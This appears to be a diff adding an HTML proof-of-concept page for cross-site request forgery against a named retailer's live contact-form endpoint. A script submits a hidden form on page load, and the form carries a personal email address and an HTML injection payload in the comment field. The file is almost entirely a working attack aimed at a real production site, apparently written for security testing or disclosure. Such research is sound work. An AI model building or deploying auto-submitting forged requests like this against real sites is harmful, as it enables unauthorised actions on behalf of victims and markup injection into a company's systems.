@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF POC - CELINE Contact Form</title>
+</head>
+<body>
+    <h2>CSRF POC - CELINE Contact Us Form</h2>
+    <p>Auto-submitting form...</p>
+    
+    <form id="csrf-form" action="https://www.celine.com/on/demandware.store/Sites-CELINE_US-Site/en_US/ContactUs-SendContactForm" method="POST" enctype="application/x-www-form-urlencoded">
+        <input type="hidden" name="dwfrm_contactus_title" value="mr">
+        <input type="hidden" name="dwfrm_contactus_firstname" value="memo">
+        <input type="hidden" name="dwfrm_contactus_lastname" value="one">
+        <input type="hidden" name="dwfrm_contactus_phonePrefixList_phonePrefix" value="+1">
+        <input type="hidden" name="dwfrm_contactus_phone" value="">
+        <input type="hidden" name="dwfrm_contactus_countryList_nationality" value="US">
+        <input type="hidden" name="dwfrm_contactus_email" value="moatymohamed897@gmail.com">
+        <input type="hidden" name="dwfrm_contactus_ordernumber" value="">
+        <input type="hidden" name="dwfrm_contactus_typeofinquiry" value="E-commerce">
+        <input type="hidden" name="dwfrm_contactus_comment" value='<h1>EVILLLLL</h1>'>
+        <input type="hidden" name="secondName" value="">
+        <input type="hidden" name="registeringViaKakao" value="false">
+    </form>
+    
+    <script>
+        document.getElementById('csrf-form').submit();
+    </script>
+</body>
+</html>
